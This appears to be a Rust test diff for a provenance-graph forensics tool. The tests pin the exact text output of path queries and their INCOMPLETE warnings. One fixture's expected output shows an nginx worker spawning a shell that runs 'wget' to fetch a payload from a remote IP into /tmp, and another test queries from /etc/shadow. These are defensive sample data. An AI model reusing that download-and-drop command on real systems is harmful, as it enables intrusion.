@@ -661,7 +661,8 @@ fn one_incomplete_pair_makes_the_aggregate_incomplete() {
     assert_eq!(code, ExitCode::Incomplete, "the earlier pair was severed");
 }
 
-/// The text surface must say so; Task 3 owns the renderers.
+/// The shallow-severance route must say so in text; the whole output is pinned
+/// below, this is the quick probe.
 #[test]
 fn an_incomplete_path_says_so_in_text() {
     let g = write_fixture(
@@ -671,4 +672,147 @@ fn an_incomplete_path_says_so_in_text() {
     let (out, _) =
         run_path_query(&g, "pid:100", "pid:101", "0", Format::Text, false).expect("query");
     assert!(out.contains("INCOMPLETE"), "{out}");
+}
+
+// ---- whole-text path output ----------------------------------------------
+//
+// Every assertion below compares the COMPLETE output, line by line, so line
+// order and inner spacing are pinned. A `contains` probe pins neither, which is
+// how a mis-rendered line once lived for a whole branch.
+
+fn path_text(name: &str, g: aetia_graph::Graph, from: &str, to: &str) -> String {
+    let p = write_fixture(name, g);
+    let (out, code) = run_path_query(&p, from, to, "0", Format::Text, false).expect("query");
+    assert_eq!(code, ExitCode::Ok);
+    out
+}
+
+fn lines(ls: &[&str]) -> String {
+    let mut s = ls.join("\n");
+    s.push('\n');
+    s
+}
+
+#[test]
+fn the_whole_incomplete_negative_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-negative-incomplete",
+        aetia_fixtures::path_severed_frontier(),
+        "pid:100",
+        "path:/tmp/island",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "no path from pid:100 to path:/tmp/island at or after 1970-01-01T00:00:00.000000000Z",
+            "from: 1 match   to: 1 match",
+            "INCOMPLETE: 1 expanded node had outbound edges dropped at ingest, so this",
+            "absence is unproven",
+            "  severed: File /tmp/mid (the onward edges of /tmp/mid were dropped)",
+        ])
+    );
+}
+
+#[test]
+fn the_whole_complete_negative_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-negative-complete",
+        aetia_fixtures::false_dependency(),
+        "path:/etc/shadow",
+        "path:/tmp/vUgefal",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "no path from path:/etc/shadow to path:/tmp/vUgefal at or after 1970-01-01T00:00:00.000000000Z",
+            "from: 1 match   to: 1 match",
+        ]),
+        "a proven absence carries no INCOMPLETE block at all"
+    );
+}
+
+/// C2: the pair that returns the route is itself incomplete. This is the case
+/// the spec's section 2 cares most about on the positive side: a route found,
+/// with a shorter one possibly hidden.
+#[test]
+fn the_whole_incomplete_route_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-route-incomplete",
+        aetia_fixtures::path_severed_shallow(),
+        "pid:100",
+        "pid:101",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "path   hops: 2   from 1970-01-01T00:00:00.000001000Z to 1970-01-01T00:00:00.000002000Z",
+            "after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match",
+            "resolved: node#0 -> node#2",
+            "INCOMPLETE: 1 expanded node had outbound edges dropped at ingest, so a shorter",
+            "route may exist that this graph cannot show",
+            "  severed: Process 100 start (an outbound edge of the start process was dropped)",
+            "",
+            "Process 100 start",
+            "+- Write  00:00:00.000  rec#1",
+            "   File /tmp/mid",
+            "   +- Read  00:00:00.000  rec#2",
+            "      Process 101 end",
+        ])
+    );
+}
+
+#[test]
+fn the_whole_complete_route_is_pinned_byte_for_byte() {
+    let out = path_text(
+        "wt-route-complete",
+        aetia_fixtures::wget_drop(),
+        "pid:4721",
+        "path:/tmp/vUgefal",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "path   hops: 3   from 1970-01-01T00:00:00.000002000Z to 1970-01-01T00:00:00.000004000Z",
+            "after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match",
+            "resolved: node#1 -> node#4",
+            "",
+            "Process 4721 nginx: worker process",
+            "+- Spawn  00:00:00.000  rec#18419006",
+            "   Process 4988 /bin/sh -c wget http://81.49.200.166/vUgefal",
+            "   +- Spawn  00:00:00.000  rec#18419112",
+            "      Process 4991 wget http://81.49.200.166/vUgefal",
+            "      +- Write  00:00:00.000  rec#18429372",
+            "         File /tmp/vUgefal",
+        ])
+    );
+}
+
+/// The count phrase is the one piece of grammar in the block: `1 node had`,
+/// `2 nodes had`. Both severed nodes are listed, in ascending node-id order.
+#[test]
+fn two_severed_nodes_are_counted_in_the_plural_and_listed_in_order() {
+    let out = path_text(
+        "wt-plural",
+        aetia_fixtures::path_severed_ordered(),
+        "pid:100",
+        "pid:101",
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "path   hops: 2   from 1970-01-01T00:00:00.000001000Z to 1970-01-01T00:00:00.000003000Z",
+            "after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match",
+            "resolved: node#2 -> node#3",
+            "INCOMPLETE: 2 expanded nodes had outbound edges dropped at ingest, so a shorter",
+            "route may exist that this graph cannot show",
+            "  severed: Process 102 mid (the outbound edges of both start and mid were dropped)",
+            "  severed: Process 100 start (the outbound edges of both start and mid were dropped)",
+            "",
+            "Process 100 start",
+            "+- Spawn  00:00:00.000  rec#2",
+            "   Process 102 mid",
+            "   +- Spawn  00:00:00.000  rec#3",
+            "      Process 101 end",
+        ])
+    );
 }
